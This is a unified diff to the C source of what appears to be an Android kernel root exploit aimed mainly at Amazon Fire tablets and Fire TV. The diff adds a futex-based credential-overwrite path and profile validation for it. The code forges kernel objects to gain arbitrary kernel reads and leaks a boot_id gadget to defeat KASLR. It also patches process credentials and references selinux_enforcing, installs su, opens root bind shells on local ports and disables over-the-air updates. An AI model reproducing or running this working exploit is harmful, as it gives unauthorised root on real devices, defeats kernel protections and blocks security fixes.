@@ -115,6 +115,7 @@ static int stamp_sock = -1;
 static int root_listener = -1;
 static int bind_listener = -1;
 static int lm_listener = -1;
+static int g_is_amazon = 0;
 static int g_krw_fd = -1;
 static int g_stamp_offset = -1;
 static int g_stamp_hit = -1;
@@ -823,7 +824,7 @@ static int root_shell_client(void) {
     int fd = root_connect();
     if (fd < 0)
         return 1;
-    int status = gl_shell_request(fd);
+    int status = gl_shell_relay(fd);
     close(fd);
     return status < 0 ? 1 : status;
 }
@@ -934,11 +935,13 @@ static int prepare_root_listener(void) {
     }
     root_listener = s;
     bind_listener = gl_shell_bind_listener(GL_BIND_SHELL_PORT);
-    lm_listener = gl_shell_bind_listener(GL_LM_SHELL_PORT);
     if (bind_listener < 0)
         bad("cannot bind port %d, errno %d", GL_BIND_SHELL_PORT, errno);
-    if (lm_listener < 0)
-        bad("cannot bind port %d, errno %d", GL_LM_SHELL_PORT, errno);
+    if (g_is_amazon) {
+        lm_listener = gl_shell_bind_listener(GL_LM_SHELL_PORT);
+        if (lm_listener < 0)
+            bad("cannot bind port %d, errno %d", GL_LM_SHELL_PORT, errno);
+    }
     return 1;
 }
 
@@ -978,7 +981,7 @@ static void root_server(void) {
             pid_t session = fork();
             if (session == 0) {
                 close_root_listeners();
-                gl_shell_serve_socket(cs, raw);
+                gl_shell_serve_socket(cs, raw, NULL);
                 _exit(0);
             }
             close(cs);
@@ -1001,6 +1004,22 @@ static void root_server(void) {
         if (cmd[0] == GL_PATCH_REQUEST) {
             unsigned char reply = patch_client_credentials(c, cmd + 1) ? 0 : 1;
             write(c, &reply, 1);
+            for (unsigned i = 0; i < passed_count; i++)
+                close(passed[i]);
+            close(c);
+            continue;
+        }
+        if (cmd[0] == GL_RELAY_REQUEST) {
+            struct winsize ws;
+            int have_ws = n >= 1 + (long)sizeof(ws);
+            if (have_ws)
+                memcpy(&ws, cmd + 1, sizeof(ws));
+            pid_t session = fork();
+            if (session == 0) {
+                close_root_listeners();
+                gl_shell_serve_socket(c, 0, have_ws ? &ws : NULL);
+                _exit(0);
+            }
             for (unsigned i = 0; i < passed_count; i++)
                 close(passed[i]);
             close(c);
@@ -1037,6 +1056,7 @@ static void root_server(void) {
             dup2(c, 2);
             close_root_listeners();
             close(c);
+            gl_shell_become_root();
             execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
             _exit(127);
         }
@@ -1133,10 +1153,13 @@ static ssize_t kernel_read_once(int fd, gl_word target, void *data, size_t len) 
     uint8_t blob[96];
     memset(blob, 0x41, sizeof(blob));
     forge_unlocked_mutex(blob);
+    unsigned cfb_nrf = g_profile.layout.configfs_needs_read_fill_off
+                           ? g_profile.layout.configfs_needs_read_fill_off
+                           : CFB_NEEDS_READ_FILL;
     blob_word(blob, CFB_PAGE, target - g_krw_pos);
-    blob_word(blob, CFB_NEEDS_READ_FILL, 0);
-    blob[CFB_READ_IN_PROGRESS - ASHMEM_NAME_PREFIX_LEN] = 0;
-    blob[CFB_WRITE_IN_PROGRESS - ASHMEM_NAME_PREFIX_LEN] = 0;
+    blob_word(blob, cfb_nrf, 0);
+    blob[cfb_nrf + 4u - ASHMEM_NAME_PREFIX_LEN] = 0;
+    blob[cfb_nrf + 5u - ASHMEM_NAME_PREFIX_LEN] = 0;
     if (set_ashmem_blob(fd, blob, sizeof(blob)))
         return -1;
     errno = 0;
@@ -1511,9 +1534,67 @@ static int validate_ldisc_profile(char *error, size_t error_size) {
     return 1;
 }
 
+static int validate_stamp_profile(char *error, size_t error_size) {
+    if (GL_WORD != 8u) {
+        snprintf(error, error_size, "futex-stamp-cred-v1 is an arm64 path");
+        return 0;
+    }
+    if (!g_profile.exploit.kaslr) {
+        snprintf(error, error_size, "futex-stamp-cred-v1 requires exploit.kaslr=1");
+        return 0;
+    }
+    const gl_word pointers[] = {
+        (gl_word)g_profile.addr.init_task,          (gl_word)g_profile.addr.init_cred,
+        (gl_word)g_profile.addr.selinux_enforcing,  (gl_word)g_profile.addr.bootid_data,
+        (gl_word)g_profile.addr.scratch_base,       (gl_word)g_profile.addr.kernel_image_base,
+    };
+    for (unsigned i = 0; i < sizeof(pointers) / sizeof(pointers[0]); i++)
+        if (!kernel_ptr(pointers[i])) {
+            snprintf(error, error_size, "stamp profile has invalid kernel address %llx",
+                     GL_A(pointers[i]));
+            return 0;
+        }
+    if (!g_profile.layout.waiter_size || g_profile.layout.waiter_size > 0x80u ||
+        !g_profile.layout.mcast_copy_size || g_profile.layout.mcast_copy_size > 512u ||
+        (uint64_t)g_profile.layout.mcast_waiter_off + g_profile.layout.waiter_size >
+            g_profile.layout.mcast_copy_size ||
+        g_profile.layout.waiter_prio_off + 4u > g_profile.layout.waiter_size ||
+        g_profile.layout.waiter_wake_state_off + 4u > g_profile.layout.waiter_size) {
+        snprintf(error, error_size, "stamp profile has bad stamp geometry");
+        return 0;
+    }
+    if (!g_profile.layout.lock_anchor_stride || (g_profile.layout.lock_anchor_stride & 7u)) {
+        snprintf(error, error_size, "stamp profile has bad lock anchor stride");
+        return 0;
+    }
+    const uint32_t offsets[] = {
+        g_profile.layout.task_tasks_off, g_profile.layout.task_real_cred_off,
+        g_profile.layout.task_cred_off,  g_profile.layout.task_comm_off,
+    };
+    for (unsigned i = 0; i < sizeof(offsets) / sizeof(offsets[0]); i++)
+        if (!offsets[i] || (offsets[i] & 7u)) {
+            snprintf(error, error_size, "stamp profile has a bad struct offset %08x", offsets[i]);
+            return 0;
+        }
+    if (g_profile.layout.task_real_cred_off + GL_WORD != g_profile.layout.task_cred_off) {
+        snprintf(error, error_size, "stamp profile cred offsets are not adjacent");
+        return 0;
+    }
+    long cpus = sysconf(_SC_NPROCESSORS_CONF);
+    if (cpus <= 0 || WAITER_CORE >= (uint32_t)cpus || CONSUMER_CORE >= (uint32_t)cpus ||
+        WAITER_CORE == CONSUMER_CORE || CONSUMER_DELAY_US < 1000u ||
+        CONSUMER_DELAY_US > 1000000u) {
+        snprintf(error, error_size, "stamp profile has invalid CPU or timing parameters");
+        return 0;
+    }
+    return 1;
+}
+
 static int validate_loaded_profile(char *error, size_t error_size) {
     if (!strcmp(g_profile.exploit.path, "tty-ldisc-callgadget-v1"))
         return validate_ldisc_profile(error, error_size);
+    if (!strcmp(g_profile.exploit.path, "futex-stamp-cred-v1"))
+        return validate_stamp_profile(error, error_size);
     if (!strcmp(g_profile.exploit.path, "ion-phys-v1")) {
         if (!GL_ION_AVAILABLE) {
             snprintf(error, error_size, "ion-phys-v1 requires the arm64-kernel build");
@@ -1664,6 +1745,8 @@ static int run_as_root(const char *const *argv) {
 }
 
 static void disable_ota(const struct gl_runtime *runtime) {
+    if (strcmp(runtime->manufacturer, "Amazon") != 0)
+        return;
     int fire_tv = strncmp(runtime->model, "AFT", 3) == 0;
     const struct ota_cmd *list = fire_tv ? OTA_FIRETV : OTA_TABLET;
     unsigned count = fire_tv ? (unsigned)(sizeof(OTA_FIRETV) / sizeof(OTA_FIRETV[0]))
@@ -1697,8 +1780,10 @@ static uint64_t leak_bootid_slide(void) {
     uint64_t sink_alias = gl_dmap_alias(g_profile.addr.page_offset, g_profile.addr.kernel_image_base,
                                         g_profile.addr.phys_offset, g_profile.addr.phys_load,
                                         g_profile.addr.leak_sink);
-    if (value_alias < GL_HEAP_LOW || value_alias >= GL_HEAP_HIGH || sink_alias < GL_HEAP_LOW ||
-        sink_alias >= GL_HEAP_HIGH) {
+    uint64_t lin_lo = g_profile.addr.page_offset;
+    uint64_t lin_hi = g_profile.addr.page_offset + (GL_HEAP_HIGH - GL_HEAP_LOW);
+    if (value_alias < lin_lo || value_alias >= lin_hi || sink_alias < lin_lo ||
+        sink_alias >= lin_hi) {
         bad("boot_id leak aliases 0x%llx 0x%llx fall outside the linear map",
             (unsigned long long)value_alias, (unsigned long long)sink_alias);
         return GL_SLIDE_BAD;
@@ -1772,7 +1857,11 @@ static int relocate_profile_for_kaslr(void) {
     }
     uint64_t slide = leak_bootid_slide();
     if (slide == GL_SLIDE_BAD) {
-        bad("could not leak the kernel base, no boot_id gadget and perf sampling is blocked");
+        if (g_profile.addr.leak_sink && g_profile.addr.leak_value && g_profile.addr.leak_text_anchor &&
+            g_profile.addr.page_offset)
+            bad("boot_id gadget ran but did not leak a valid kernel base");
+        else
+            bad("could not leak the kernel base, no boot_id gadget and perf sampling is blocked");
         return 0;
     }
     if (slide == 0) {
@@ -1792,29 +1881,34 @@ static int relocate_profile_for_kaslr(void) {
     g_profile.addr.configfs_write_file += slide;
     g_profile.addr.selinux_enforcing += slide;
     g_profile.addr.kernel_image_base += slide;
+    if (g_profile.addr.init_cred)
+        g_profile.addr.init_cred += slide;
+    if (g_profile.addr.bootid_data)
+        g_profile.addr.bootid_data += slide;
+    if (g_profile.addr.scratch_base)
+        g_profile.addr.scratch_base += slide;
     return 1;
 }
 
 static int gl_finish_root(const struct gl_runtime *runtime, int no_shell, int want_menu) {
     const char *su = gl_shell_install_su();
     if (su) {
-        char why[192] = {0};
-        const char *on_path = gl_shell_bind_su(why, sizeof(why));
-        if (on_path) {
-            good("su at %s", on_path);
-        } else {
-            good("su at %s", su);
-            bad("cannot bind su onto PATH, %s", why);
-        }
+        const char *on_path = gl_shell_bind_su(NULL, 0);
+        if (on_path)
+            good("su on PATH at %s", on_path);
+        else
+            good("su ready at %s", su);
     } else {
         bad("su install failed, use --shell for a root shell");
     }
     disable_ota(runtime);
-    const char *menu = gl_shell_write_menu();
-    if (menu)
-        info("utility menu at %s, open it with --menu", menu);
+    if (g_is_amazon) {
+        const char *menu = gl_shell_write_menu();
+        if (menu)
+            info("utility menu at %s, open it with --menu", menu);
+    }
     if (bind_listener >= 0)
-        info("bind shell on 127.0.0.1:%d, connect with nc from an adb shell", GL_BIND_SHELL_PORT);
+        info("bind shell on 127.0.0.1:%d", GL_BIND_SHELL_PORT);
     if (lm_listener >= 0)
         info("raw shell on 127.0.0.1:%d for launcher manager", GL_LM_SHELL_PORT);
 
@@ -1855,6 +1949,7 @@ static int gl_finish_root(const struct gl_runtime *runtime, int no_shell, int wa
 }
 
 #include "gl_ldisc.h"
+#include "gl_stamp.h"
 
 int main(int argc, char **argv) {
     if (argc >= 1 && gl_shell_invoked_as_su(argv[0]))
@@ -1898,6 +1993,7 @@ int main(int argc, char **argv) {
         bad("cannot identify this device, %s", profile_error);
         return 64;
     }
+    g_is_amazon = strcmp(runtime.manufacturer, "Amazon") == 0;
     if (!gl_profile_select(NULL, &runtime, &g_profile, profile_error,
                               sizeof(profile_error)) ||
         !validate_loaded_profile(profile_error, sizeof(profile_error))) {
@@ -1914,12 +2010,13 @@ int main(int argc, char **argv) {
         return 0;
     }
 
+    if (g_profile.layout.mm_obj_size)
+        g_mm_obj_size = g_profile.layout.mm_obj_size;
+
     if (!relocate_profile_for_kaslr())
         return 2;
 
     if (!strcmp(g_profile.exploit.path, "tty-ldisc-callgadget-v1")) {
-        if (g_profile.layout.mm_obj_size)
-            g_mm_obj_size = g_profile.layout.mm_obj_size;
         g_reclaim_fill = gl_ldisc_fill_page;
         if (!prepare_reclaimed_page()) {
             bad("cannot prepare a writable kernel page");
@@ -1927,6 +2024,9 @@ int main(int argc, char **argv) {
         }
         return gl_ldisc_root(&runtime, no_shell, want_menu);
     }
+
+    if (!strcmp(g_profile.exploit.path, "futex-stamp-cred-v1"))
+        return gl_stamp_root(&runtime, no_shell, want_menu);
 
     if (!prepare_stack_stamp()) {
 #if STAMP_SWEEP_METHODS
@@ -1985,7 +2085,7 @@ int main(int argc, char **argv) {
         return 5;
     }
     gl_word check = 0;
-    if (!kernel_read_word(afd, g_fake_fops + FOPS_READ, &check) ||
+    if (!kernel_read_word(afd, g_fake_fops + FOPS_SLOT(fops_read_off, FOPS_READ), &check) ||
         check != fops_fn(CONFIGFS_READ_FILE)) {
         bad("kernel read came back 0x%llx, errno %d", GL_A(check), errno);
         for (;;)
